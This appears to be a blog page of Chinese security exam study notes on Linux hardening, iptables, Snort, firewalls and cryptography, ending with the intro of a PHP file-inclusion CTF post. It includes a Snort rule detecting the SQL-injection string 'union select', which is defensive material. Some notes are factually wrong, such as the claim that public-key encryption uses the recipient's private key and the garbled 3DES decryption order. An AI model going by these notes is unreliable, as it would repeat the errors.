+<p>第一个root代表所属用户，第二个root代表所属组；</p>
+<p>去除文件的执行权限命令：</p>
+<p>chmod a-x openvpn</p>
+<p>chmod ugo-x openvpn</p>
+<p>chmod 644 openvpn</p>
+<p>为所有用户添加可执行权限：</p>
+<p>chmod +x file</p>
+<p>chmod a+x file</p>
+<p>chmod ugo+x file</p>
+<p>chmod -R 用于递归修改权限。-R, —recursive 表示“递归地更改文件和目录”。</p>
+<h2 id="Linux系统安全增强"><a href="#Linux系统安全增强" class="headerlink" title="Linux系统安全增强"></a>Linux系统安全增强</h2><p>最小化系统网络服务：</p>
+<p>inetd.conf 的文件权限设置为 600；</p>
+<p>inetd.conf 的文件属主为 root；</p>
+<p>services 的文件权限设置为 644；</p>
+<p>services 的文件属主为 root。</p>
+<p>限制远程访问：</p>
+<p>/etc/hosts.allow 和 /etc/hosts.deny 允许和禁止远程主机对本地服务的访问。</p>
+<p>白名单的安全性会更高一些；</p>
+<p>vim /etc/hosts.allow</p>
+<div class="table-container">
+<table>
+<thead>
+<tr>
+<th>允许内容</th>
+<th>书写格式</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>ssh 允许单个 IP</td>
+<td><code>sshd:192.168.220.1</code></td>
+</tr>
+<tr>
+<td>ssh 允许 IP 段</td>
+<td><code>sshd:192.168.220.</code></td>
+</tr>
+<tr>
+<td>telnet 允许单个 IP</td>
+<td><code>in.telnetd:192.168.220.1</code></td>
+</tr>
+<tr>
+<td>telnet 允许 IP 段</td>
+<td><code>in.telnetd:192.168.221.</code></td>
+</tr>
+</tbody>
+</table>
+</div>
+<p>用户超时注销：TMOUT=600 所有用户在10分钟无操作后自动注销；</p>
+<h2 id="访问控制策略"><a href="#访问控制策略" class="headerlink" title="访问控制策略"></a>访问控制策略</h2><p>两个网络安全模型：BLP模型和Biba模型。</p>
+<p>BLP：Bell-LaPadula BLP机密性模型，防止非授权信息访问扩展。</p>
+<ul>
+<li>简单安全特性：不能向上读，只能向下读；</li>
+<li>*特性：只能向上写，不能向下写；</li>
+</ul>
+<p>机密性模型，不能保证完整性，因为可以向上写会破坏完整性。</p>
+<p>Biba模型：防止非授权篡改，保证信息系统完整性。</p>
+<ul>
+<li>简单安全特性：不能向下读；</li>
+<li>*特性：不能向上写；</li>
+<li>调用特性：不能向上调；</li>
+</ul>
+<p>访问控制三要素：主体、客体、（访问控制数据库、参考监视器、审计库）；</p>
+<h2 id="Linux密码管理"><a href="#Linux密码管理" class="headerlink" title="Linux密码管理"></a>Linux密码管理</h2><p>超级用户 root UID=0</p>
+<p>系统密码文件： /etc/passwd 对所有用户可读（644）；</p>
+<p>root:x:0:0:root:/root:/bin/bash</p>
+<p>用户名：加密口令占位：用户ID：组ID：用户全名或描述：登录目录：登录shell</p>
+<p>第二列是用户的口令或密码，若为x则表示密码存储到了/etc/shadow中</p>
+<p>/etc/shadow 只有root能读 （400）存储密码详细信息</p>
+<p>用户名：用户加密后的口令（若为空则不需口令即可登录，若为*则表示用户禁用）</p>
+
+      
+    </div>
+
+    
+    
+    
+
+    <footer class="post-footer">
+        <div class="post-eof"></div>
+      
+    </footer>
+  </article>
+</div>
+
+
+
+
+    
+
+
+<div class="post-block">
+  
+  
+
+  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="">
+    <link itemprop="mainEntityOfPage" href="https://zyufoye.github.io/2026/08/07/iptables/">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="/uploads/kehan.jpg">
+      <meta itemprop="name" content="Aono">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="Aono Note">
+      <meta itemprop="description" content="专注于网络安全学习与实践的个人博客，记录AI安全、攻防技术、漏洞分析、工具使用与踩坑经验。 不生产知识，只做知识的搬运工。">
+    </span>
+
+    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
+      <meta itemprop="name" content=" | Aono Note">
+      <meta itemprop="description" content="">
+    </span>
+      <header class="post-header">
+        <h2 class="post-title" itemprop="name headline">
+          <a href="/2026/08/07/iptables/" class="post-title-link" itemprop="url">iptables</a>
+        </h2>
+
+        <div class="post-meta-container">
+          <div class="post-meta">
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar"></i>
+      </span>
+      <span class="post-meta-item-text">发表于</span>
+      
+
+      <time title="创建时间：2026-08-07 07:34:34 / 修改时间：07:44:41" itemprop="dateCreated datePublished" datetime="2026-08-07T07:34:34+08:00">2026-08-07</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-folder"></i>
+      </span>
+      <span class="post-meta-item-text">分类于</span>
+        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
+          <a href="/categories/%E8%BD%AF%E8%80%83/" itemprop="url" rel="index"><span itemprop="name">软考</span></a>
+        </span>
+    </span>
+
+  
+</div>
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody">
+          <p>iptables四表五链</p>
+<h3 id="默认的-4-个规则表"><a href="#默认的-4-个规则表" class="headerlink" title="默认的 4 个规则表"></a>默认的 4 个规则表</h3><ul>
+<li><strong>raw 表</strong>：确定是否对该数据包进行状态跟踪  </li>
+<li><strong>mangle 表</strong>：为数据包设置标记  </li>
+<li><strong>nat 表</strong>：修改数据包中的源、目的 IP 地址或端口  </li>
+<li><strong><font style="color:#DF2A3F;">filter 表</font></strong><font style="color:#DF2A3F;">：确定是否放行该数据包（过滤）</font></li>
+</ul>
+<hr>
+<h3 id="默认的-5-种规则链"><a href="#默认的-5-种规则链" class="headerlink" title="默认的 5 种规则链"></a>默认的 5 种规则链</h3><ul>
+<li><strong><font style="color:#DF2A3F;">INPUT</font></strong><font style="color:#DF2A3F;">：处理入站数据包  </font></li>
+<li><strong><font style="color:#DF2A3F;">OUTPUT</font></strong><font style="color:#DF2A3F;">：处理出站数据包  </font></li>
+<li><strong><font style="color:#DF2A3F;">FORWARD</font></strong><font style="color:#DF2A3F;">：处理转发的数据包</font>  </li>
+<li><strong>PREROUTING</strong>：在进行路由选择前处理数据包  </li>
+<li><strong>POSTROUTING</strong>：在进行路由选择后处理数据包</li>
+</ul>
+<hr>
+<h3 id="规则表与规则链的对应关系"><a href="#规则表与规则链的对应关系" class="headerlink" title="规则表与规则链的对应关系"></a>规则表与规则链的对应关系</h3><div class="table-container">
+<table>
+<thead>
+<tr>
+<th>规则表</th>
+<th>定义</th>
+<th>包含的规则链</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>raw 表</strong></td>
+<td>确定是否对该数据包进行状态跟踪。</td>
+<td>OUTPUT、PREROUTING</td>
+</tr>
+<tr>
+<td><strong>mangle 表</strong></td>
+<td>修改数据包内容，用来做流量整形的，给数据包设置标记。</td>
+<td>INPUT、OUTPUT、FORWARD、PREROUTING、POSTROUTING</td>
+</tr>
+<tr>
+<td><strong>nat 表</strong></td>
+<td>负责网络地址转换，用来修改数据包中的源/目标 IP 地址或端口。</td>
+<td>OUTPUT、PREROUTING、POSTROUTING</td>
+</tr>
+<tr>
+<td><strong><font style="color:#DF2A3F;">filter 表</font></strong></td>
+<td><font style="color:#DF2A3F;">负责过滤数据包，确定是否放行该数据包（包过滤防火墙）。</font></td>
+<td><font style="color:#DF2A3F;">INPUT、FORWARD、OUTPUT</font></td>
+</tr>
+</tbody>
+</table>
+</div>
+<h3 id="iptables-命令的语法格式"><a href="#iptables-命令的语法格式" class="headerlink" title="iptables 命令的语法格式"></a>iptables 命令的语法格式</h3><ul>
+<li><code>iptables [-t 表名] 管理选项 [链名] 条件匹配 -j 执行动作</code></li>
+<li><strong>示例</strong>：<br><code>iptables -t filter -A INPUT -s 192.168.184.20 -p tcp --dport 22 -j DROP</code></li>
+</ul>
+<hr>
+<h3 id="通用参数"><a href="#通用参数" class="headerlink" title="通用参数"></a>通用参数</h3><div class="table-container">
+<table>
+<thead>
+<tr>
+<th>参数</th>
+<th>说明</th>
+<th>示例</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>-p</code> 协议</td>
+<td>指定协议（如 tcp, udp, icmp）</td>
+<td><code>iptables -A INPUT -p tcp</code></td>
+</tr>
+<tr>
+<td><code>-s</code> 源地址</td>
+<td>指定源 IP 地址</td>
+<td><code>iptables -A INPUT -s 192.168.1.1</code></td>
+</tr>
+<tr>
+<td><code>-d</code> 目的地址</td>
+<td>指定目的 IP 地址</td>
+<td><code>iptables -A INPUT -d 192.168.12.1</code></td>
+</tr>
+<tr>
+<td><code>--sport</code> 源端口</td>
+<td>指定源端口（需配合 <code>-p</code>）</td>
+<td><code>iptables -A INPUT -p tcp --sport 22</code></td>
+</tr>
+<tr>
+<td><code>--dport</code> 目的端口</td>
+<td>指定目的端口（需配合 <code>-p</code>）</td>
+<td><code>iptables -A INPUT -p tcp --dport 22</code></td>
+</tr>
+<tr>
+<td><code>-j</code> 处理动作</td>
+<td>指定匹配后的处理动作</td>
+<td>见下方动作列表</td>
+</tr>
+<tr>
+<td><code>-t</code> 指定表</td>
+<td>一般都是指定filter表</td>
+<td>默认不写就是指定filter表</td>
+</tr>
+<tr>
+<td><code>-A</code> 添加一条规则</td>
+<td>Append</td>
+<td></td>
+</tr>
+<tr>
+<td><code>-D</code> 删除一条规则</td>
+<td>Delete</td>
+<td></td>
+</tr>
+<tr>
+<td><code>-I</code> 插入一条规则</td>
+<td>Insert默认插入在第一行</td>
+<td></td>
+</tr>
+<tr>
+<td><code>-P</code> 默认策略</td>
+<td>大写P是表示默认策略</td>
+</tr>
+</tbody>
+</table>
+</div>
+<hr>
+<h3 id="常用处理动作（-j）"><a href="#常用处理动作（-j）" class="headerlink" title="常用处理动作（-j）"></a>常用处理动作（-j）</h3><div class="table-container">
+<table>
+<thead>
+<tr>
+<th>动作</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>DROP</strong></td>
+<td>直接丢弃数据包，不回应</td>
+</tr>
+<tr>
+<td><strong>REJECT</strong></td>
+<td>丢弃数据包，并回显 ICMP 不可达消息</td>
+</tr>
+<tr>
+<td><strong>LOG</strong></td>
+<td>将数据包信息记录到 syslog（继续执行后续规则）</td>
+</tr>
+<tr>
+<td><strong>ACCEPT</strong></td>
+<td>允许数据包通过</td>
+</tr>
+</tbody>
+</table>
+</div>
+<p>实现允许IP为10.0.0.2的客户端访问本机的tcp 22端口：</p>
+<p>iptables -I INPUT -s 10.0.0.2 -p tcp —dport 22 -j ACCEPT</p>
+<p>出口防火墙设置iptables默认不允许任何数据包进入：</p>
+<p>iptables -t filter -P  FORWARD -j DROP</p>
+<p>iptables -t filter -P  FORWARD DROP</p>
+<p>iptables -t filter -P  FORWARD -j REJECT</p>
+<p>iptables防火墙在设置规则时注意放行双向流量：</p>
+<p>DMZ区的网站一般开放端口是80和443；</p>
+<p>iptables -t filter -A FORWARD -p tcp —dport 80,443 -j ACCEPT （入站流量）</p>
+<p>iptables -t filter -A FORWARD -p tcp —dport 80,443 -j ACCEPT（出站放行流量）</p>
+<p>内网管理员访问网站服务器进行运维：</p>
+<p>iptables -A FORWARD -p tcp -s 192.168.11.2 -d 192.168.70.0/24 —dport 22 -j ACCEPT（内转外放行）</p>
+<p>iptables -A FORWARD -p tcp -s 192.168.70.0/24 —sport 22 -d 192.168.11.2 -j ACCEPT（外转内放行）</p>
+<h3 id="Snort入侵检测系统"><a href="#Snort入侵检测系统" class="headerlink" title="Snort入侵检测系统"></a>Snort入侵检测系统</h3><ul>
+<li>在 Snort 中有五种动作：<strong>alert</strong>、<strong>log</strong>、<strong>pass</strong>、<strong>activate</strong> 和 <strong>dynamic</strong>。</li>
+<li><strong>Alert</strong>：生成一个警报，然后记录（log）这个包。</li>
+<li><strong>Log</strong>：记录这个包。<br>Log 动作与 Alert 动作的不同在于：Alert 动作是发送告警然后记录包，Log 动作仅仅记录包。</li>
+<li><strong>Pass</strong>：丢弃（忽略）这个包。</li>
+<li><strong>Activate</strong>：报警并且激活另一条 dynamic 规则，比如进一步检验。</li>
+<li><strong>Dynamic</strong>：保持空闲直到被一条 activate 规则激活，被激活后就作为一条 log 规则执行。<br>Dynamic 规则动作由其它用 activate 动作的规则调用，在正常情况下，他们不会被用来检测包。一个动态规则仅能被一个“activate”动作激活。</li>
+</ul>
+<p>动作写在第一个空</p>
+<p><strong>Alert</strong> tcp any any → any any  (msg:”XXX”;content:”<strong>union select</strong>“;nocase;sid:110;)</p>
+
+      
+    </div>
+
+    
+    
+    
+
+    <footer class="post-footer">
+        <div class="post-eof"></div>
+      
+    </footer>
+  </article>
+</div>
+
+
+
+
+    
+
+
+<div class="post-block">
+  
+  
+
+  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="">
+    <link itemprop="mainEntityOfPage" href="https://zyufoye.github.io/2026/08/07/%E9%98%B2%E7%81%AB%E5%A2%99/">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="/uploads/kehan.jpg">
+      <meta itemprop="name" content="Aono">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="Aono Note">
+      <meta itemprop="description" content="专注于网络安全学习与实践的个人博客，记录AI安全、攻防技术、漏洞分析、工具使用与踩坑经验。 不生产知识，只做知识的搬运工。">
+    </span>
+
+    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
+      <meta itemprop="name" content=" | Aono Note">
+      <meta itemprop="description" content="">
+    </span>
+      <header class="post-header">
+        <h2 class="post-title" itemprop="name headline">
+          <a href="/2026/08/07/%E9%98%B2%E7%81%AB%E5%A2%99/" class="post-title-link" itemprop="url">防火墙</a>
+        </h2>
+
+        <div class="post-meta-container">
+          <div class="post-meta">
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar"></i>
+      </span>
+      <span class="post-meta-item-text">发表于</span>
+
+      <time title="创建时间：2026-08-07 07:34:22" itemprop="dateCreated datePublished" datetime="2026-08-07T07:34:22+08:00">2026-08-07</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar-check"></i>
+      </span>
+      <span class="post-meta-item-text">更新于</span>
+      <time title="修改时间：2026-08-22 08:59:16" itemprop="dateModified" datetime="2026-08-22T08:59:16+08:00">2026-08-22</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-folder"></i>
+      </span>
+      <span class="post-meta-item-text">分类于</span>
+        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
+          <a href="/categories/%E8%BD%AF%E8%80%83/" itemprop="url" rel="index"><span itemprop="name">软考</span></a>
+        </span>
+    </span>
+
+  
+</div>
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody">
+          <h2 id="概述"><a href="#概述" class="headerlink" title="概述"></a>概述</h2><p>为了应对网络威胁，将内部信任网络与外部公共不可信任网络进行隔离（逻辑隔离）。</p>
+<p>物理隔离设备：网闸；</p>
+<p>网闸：物理隔离，数据摆渡。不建立两个网络的直接链接，而是像一艘“数据摆渡船”，将数据以“文件”形式从一端“搬运”到另一端。在任一时刻，内外网仅有一侧与中间的隔离交换区相连。</p>
+<p>防火墙是由一些软、硬件组合而成的<strong><font style="color:#DF2A3F;">网络访问控制器，</font></strong>它根据一定的<strong><font style="color:#DF2A3F;">安全规则</font></strong>来控制流过防火墙的网络包，如<strong><font style="color:#DF2A3F;">禁止和转发</font></strong>，能够<strong><font style="color:#DF2A3F;">屏蔽被保护网络</font></strong>的内部信息、拓扑结构和运行情况，起到网络安全屏障的作用。</p>
+<p>华为防火墙对流量的操作：permit、deny</p>
+<p>Linux防火墙对流量的操作：Accept接收、Reject拒绝数据包通过（通知信息源）、Drop拒绝数据包通过（不通知信息源）</p>
+<h2 id="防火墙安全策略"><a href="#防火墙安全策略" class="headerlink" title="防火墙安全策略"></a>防火墙安全策略</h2><p>1.白名单策略：只允许符合安全规则的包通过防火墙，其他通信包进制；</p>
+<p>2.黑名单策略：禁止与安全规则相冲突的包通过防火墙；</p>
+<p>iptables防火墙</p>
+<p>Chain INPUT （policy ACCEPT）默认是policy ACCEPT接受，在里面写了规则的是不接受，所以是黑名单策略。</p>
+<h2 id="包过滤防火墙"><a href="#包过滤防火墙" class="headerlink" title="包过滤防火墙"></a>包过滤防火墙</h2><p>包过滤：在IP层实现（网络层），根据源、目的IP，源、目的端口及协议、包传递方向等包头信息判断包是否通过。</p>
+<p>优点：低负载、高通过、对用户透明；</p>
+<p>缺点：不能进行应用层的用户级别过滤；</p>
+<p>五元组：源目IP、源目端口、协议号；</p>
+<p>包过滤规则由“规则号、匹配条件、匹配操作”三部分构成，根据源目IP、源目端口、协议类型（UDP/TCP/ICMP）、通信方向、规则运算进行匹配，匹配操作有拒绝、转发、审计三种。</p>
+<p>华为ACL案例</p>
+<p>rule 10 permit tcp source any destination any source-port gt 1024 destination eq 25</p>
+<p>允许任何源IP端口大于1024对任何目的IP端口等于25进行通信。</p>
+<h2 id="⭐防火墙防御体系结构类型"><a href="#⭐防火墙防御体系结构类型" class="headerlink" title="⭐防火墙防御体系结构类型"></a>⭐防火墙防御体系结构类型</h2><ol>
+<li>基于双宿主主机防火墙：最基本防火墙结构，最少两块网卡，一块联通内网，一块联通外网；</li>
+<li>基于代理型防火墙：出口有一个过滤路由器（连外网）+代理主机（连内网）。任何外部系统对内网进行操作都要经过代理主机；</li>
+<li>基于屏蔽子网的防火墙：在代理结构中新增加一层周边网络的安全机制，使内部网络和外部网络有两层隔离带，过滤路由器A连外网，过滤路由器B连内网，中间有一个代理服务器主机（堡垒机），即使堡垒机失陷，攻击者也看不到两边的信息；</li>
+</ol>
+<p><img src="/uploads/aaaa0807.png" alt=""></p>
+
+      
+    </div>
+
+    
+    
+    
+
+    <footer class="post-footer">
+        <div class="post-eof"></div>
+      
+    </footer>
+  </article>
+</div>
+
+
+
+
+    
+
+
+<div class="post-block">
+  
+  
+
+  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="">
+    <link itemprop="mainEntityOfPage" href="https://zyufoye.github.io/2026/08/07/%E5%AF%86%E7%A0%81%E5%AD%A6%E5%8F%8A%E5%BA%94%E7%94%A8%E4%B8%93%E9%A2%98-%E8%BD%AF%E8%80%83Summer/">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="/uploads/kehan.jpg">
+      <meta itemprop="name" content="Aono">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="Aono Note">
+      <meta itemprop="description" content="专注于网络安全学习与实践的个人博客，记录AI安全、攻防技术、漏洞分析、工具使用与踩坑经验。 不生产知识，只做知识的搬运工。">
+    </span>
+
+    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
+      <meta itemprop="name" content=" | Aono Note">
+      <meta itemprop="description" content="">
+    </span>
+      <header class="post-header">
+        <h2 class="post-title" itemprop="name headline">
+          <a href="/2026/08/07/%E5%AF%86%E7%A0%81%E5%AD%A6%E5%8F%8A%E5%BA%94%E7%94%A8%E4%B8%93%E9%A2%98-%E8%BD%AF%E8%80%83Summer/" class="post-title-link" itemprop="url">密码学及应用专题-软考Summer</a>
+        </h2>
+
+        <div class="post-meta-container">
+          <div class="post-meta">
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar"></i>
+      </span>
+      <span class="post-meta-item-text">发表于</span>
+      
+
+      <time title="创建时间：2026-08-07 07:34:07 / 修改时间：07:35:35" itemprop="dateCreated datePublished" datetime="2026-08-07T07:34:07+08:00">2026-08-07</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-folder"></i>
+      </span>
+      <span class="post-meta-item-text">分类于</span>
+        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
+          <a href="/categories/%E8%BD%AF%E8%80%83/" itemprop="url" rel="index"><span itemprop="name">软考</span></a>
+        </span>
+    </span>
+
+  
+</div>
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody">
+          <h2 id="一、密码体制分类"><a href="#一、密码体制分类" class="headerlink" title="一、密码体制分类"></a>一、密码体制分类</h2><p>密码体制分为<strong>私钥和公钥</strong>密码体制两种，介于私钥和公钥之间的密码称为<strong>混合密码体制</strong>。</p>
+<ul>
+<li>私钥密码：又称为对称密码，加密秘钥和解密密钥一致，双方事先需要通过安全渠道交换密钥；</li>
+<li>公钥密码：有两个密码，加密和解密用的密钥是不一样的；</li>
+</ul>
+<p>对称加密算法特点：</p>
+<ul>
+<li>优点：加密速度快、密文紧凑、使用长密钥时难破解；</li>
+<li>缺点：密钥分配、管理问题，无法进行源认证；</li>
+</ul>
+<p>一般使用对称密码加密大的内容（文件、消息），使用公钥密码加密小的内容（密钥、签名、哈希）</p>
+<p>常见的对称密钥加密算法：DES、3DES、AES、RC4/5、IDEA；</p>
+<p>DES密钥长度56，3DES密钥长度112。</p>
+<p>公钥密码体制称为非对称加密体制：A→B发送数据，A在进行数据加密时使用B的私钥，B收到数据后再用B的私钥解密。</p>
+<ul>
+<li>优点：密钥分发方便、密钥保管量少、支持数字签名；</li>
+<li>缺点：加密速度慢（计算量大，不适合加密大数据）、数据膨胀率高；</li>
+</ul>
+<p>每个实体都有两个密钥：公钥公开、私钥自己保存：</p>
+<ul>
+<li>公钥加密，私钥解密可实现保密通信</li>
+<li>私钥加密，公钥解密可实现数字签名（私钥签名，公钥验证）</li>
+</ul>
+<p>常见的非对称加密算法：RSA（密钥512、1024或2048位）、Elgamal、ECC（椭圆曲线算法）、背包算法、Rabin、DH等；</p>
+<p>对称加密算法总结</p>
+<div class="table-container">
+<table>
+<thead>
+<tr>
+<th>算法</th>
+<th>解释</th>
+<th>特点</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>DES</td>
+<td>Data Encrytion Standard，数据加密标准，分组加密算法，移位+替换，速度快，密钥易产生</td>
+<td>分组长度64位，有效密钥长度56位</td>
+</tr>
+<tr>
+<td>3DES</td>
+<td>三重DES（TDEA），使用DES对明文进行“加密-解密-加密”操作：<br/>加密：K1加密→K2解密→K3加密<br/>解密：K3解密→K2加密→K3解密<br/>K1=K3</td>
+<td>密钥长度112位</td>
+</tr>
+<tr>
+<td>IDEA</td>
+<td>International Data Encryption Algorithm，国际数据加密算法。混合使用来自不同代数群中的运算</td>
+<td>明文和密文分组都是64位，密钥长度128位，用于PGP</td>
+</tr>
+<tr>
+<td>AES</td>
+<td>Advanced Encrytion Standard，高级加密标准，可以通过硬件实现，像3DES一样安全。</td>
+<td>分组长度128位，支持128，192，256位三种密钥长度</td>
+</tr>
+<tr>
+<td>RC4/5</td>
+<td>流加密算法，用于WiFi，加密速度快，可达DES10倍。</td>
+<td>分组和密钥长度都可变</td>
+</tr>
+</tbody>
+</table>
+</div>
+<p>混合密码体制：</p>
+<p>Alice用对称密钥加密消息，然后把对称密钥用Bob的公钥进行加密，生成数字信封，连同加密消息一起发给Bob；</p>
+<p>Bob收到消息后，用私钥对数字信息进行解密，拿到对称密钥，对加密消息进行解密得到明文；</p>
+<p>用非对称密钥解决了对称密钥的密钥分发问题；</p>
+<h2 id="二、DES加密过程"><a href="#二、DES加密过程" class="headerlink" title="二、DES加密过程"></a>二、DES加密过程</h2><p>DES的S盒要知道是什么，针对S盒的输入和输出要会计算：</p>
+<div class="table-container">
+<table>
+<thead>
+<tr>
+<th></th>
+<th>0</th>
+<th>1</th>
+<th>2</th>
+<th>3</th>
+<th>4</th>
+<th>5</th>
+<th>6</th>
+<th>7</th>
+<th>8</th>
+<th>9</th>
+<th>10</th>
+<th>11</th>
+<th>12</th>
+<th>13</th>
+<th>14</th>
+<th>15</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>0</td>
+<td>12</td>
+<td>1</td>
+<td>10</td>
+<td>15</td>
+<td>9</td>
+<td>2</td>
+<td>6</td>
+<td>8</td>
+<td>0</td>
+<td>13</td>
+<td>3</td>
+<td>4</td>
+<td>14</td>
+<td>7</td>
+<td>5</td>
+<td>11</td>
+</tr>
+<tr>
+<td>1</td>
+<td>10</td>
+<td>15</td>
+<td>4</td>
+<td>2</td>
+<td>7</td>
+<td>12</td>
+<td>9</td>
+<td>5</td>
+<td>6</td>
+<td>1</td>
+<td>13</td>
+<td>14</td>
+<td>0</td>
+<td>11</td>
+<td>3</td>
+<td>8</td>
+</tr>
+<tr>
+<td>2</td>
+<td>9</td>
+<td>14</td>
+<td>15</td>
+<td>5</td>
+<td>2</td>
+<td>8</td>
+<td>12</td>
+<td>3</td>
+<td>7</td>
+<td>0</td>
+<td>4</td>
+<td>10</td>
+<td>1</td>
+<td>13</td>
+<td>11</td>
+<td>6</td>
+</tr>
+<tr>
+<td>3</td>
+<td>4</td>
+<td>3</td>
+<td>2</td>
+<td>12</td>
+<td>9</td>
+<td>5</td>
+<td>15</td>
+<td>10</td>
+<td>11</td>
+<td>14</td>
+<td>1</td>
+<td>7</td>
+<td>6</td>
+<td>0</td>
+<td>8</td>
+<td>13</td>
+</tr>
+</tbody>
+</table>
+</div>
+<p>如果该S盒输入110011，则其二进制输出为（1110）</p>
+<p>计算过程，6位输出第一位和最后一位是行：11，中间四位是列1001，二进制11转换为十进制是3，二进制1001转换为十进制是9，第3行第9列是14，14转换为二进制是1110。</p>
+<h2 id="三、国产加密算法-SM系列"><a href="#三、国产加密算法-SM系列" class="headerlink" title="三、国产加密算法-SM系列"></a>三、国产加密算法-SM系列</h2><p>《中华人民共和国密码法》把密码分为核心密码，普通密码和商用密码，核心、普通密码用于保护国家秘密信息，属于国家秘密，商用密码大家才能够使用。</p>
+<div class="table-container">
+<table>
+<thead>
+<tr>
+<th>算法名称</th>
+<th>算法特征描述</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>SM1</td>
+<td>对称加密，分组长度和密钥长度都是128bit</td>
+</tr>
+<tr>
+<td>SM2</td>
+<td>非对称加密，公钥加密算法（椭圆曲线）</td>
+</tr>
+<tr>
+<td>SM3</td>
+<td>杂凑算法（哈希算法），分组512位，输出256位</td>
+</tr>
+<tr>
+<td>SM4</td>
+<td>对称加密，分组和密钥都是128bit</td>
+</tr>
+<tr>
+<td>SM9</td>
+<td>标识密码算法，本质非对称，支持公钥加密、密钥交换、数字签名等</td>
+</tr>
+</tbody>
+</table>
+</div>
+<p>对称密码分为两类：分组密码和流密码（RC体系），除了RC体系其他都是分组密码。</p>
+
+      
+    </div>
+
+    
+    
+    
+
+    <footer class="post-footer">
+        <div class="post-eof"></div>
+      
+    </footer>
+  </article>
+</div>
+
+
+
+
+    
+
+
+<div class="post-block">
+  
+  
+
+  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="">
+    <link itemprop="mainEntityOfPage" href="https://zyufoye.github.io/2026/08/03/PHP%E4%BC%AA%E5%8D%8F%E8%AE%AE%E8%AF%A6%E8%A7%A3%E4%B8%8ECTF%E7%A4%BA%E4%BE%8B/">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="/uploads/kehan.jpg">
+      <meta itemprop="name" content="Aono">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="Aono Note">
+      <meta itemprop="description" content="专注于网络安全学习与实践的个人博客，记录AI安全、攻防技术、漏洞分析、工具使用与踩坑经验。 不生产知识，只做知识的搬运工。">
+    </span>
+
+    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
+      <meta itemprop="name" content=" | Aono Note">
+      <meta itemprop="description" content="">
+    </span>
+      <header class="post-header">
+        <h2 class="post-title" itemprop="name headline">
+          <a href="/2026/08/03/PHP%E4%BC%AA%E5%8D%8F%E8%AE%AE%E8%AF%A6%E8%A7%A3%E4%B8%8ECTF%E7%A4%BA%E4%BE%8B/" class="post-title-link" itemprop="url">PHP伪协议详解与CTF示例</a>
+        </h2>
+
+        <div class="post-meta-container">
+          <div class="post-meta">
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar"></i>
+      </span>
+      <span class="post-meta-item-text">发表于</span>
+      
+
+      <time title="创建时间：2026-08-03 17:21:34 / 修改时间：17:25:36" itemprop="dateCreated datePublished" datetime="2026-08-03T17:21:34+08:00">2026-08-03</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-folder"></i>
+      </span>
+      <span class="post-meta-item-text">分类于</span>
+        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
+          <a href="/categories/CTF/" itemprop="url" rel="index"><span itemprop="name">CTF</span></a>
+        </span>
+    </span>
+
+  
+</div>
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody">
+          <h1 id="PHP伪协议详解与CTF示例"><a href="#PHP伪协议详解与CTF示例" class="headerlink" title="PHP伪协议详解与CTF示例"></a>PHP伪协议详解与CTF示例</h1><h2 id="前言"><a href="#前言" class="headerlink" title="前言"></a>前言</h2><p>在 Web 安全以及 CTF 竞赛中，<strong>文件包含漏洞（File Inclusion, LFI/RFI）</strong> 是一种极其常见的漏洞类型。而在利用文件包含漏洞时，<strong>PHP 伪协议（PHP Pseudo-protocols / Stream Wrappers）</strong> 无疑是我们手中最强大的工具之一。本文将对 PHP 伪协议的分类、原理进行系统梳理，并通过一个典型的 CTF 题目加深理解。</p>
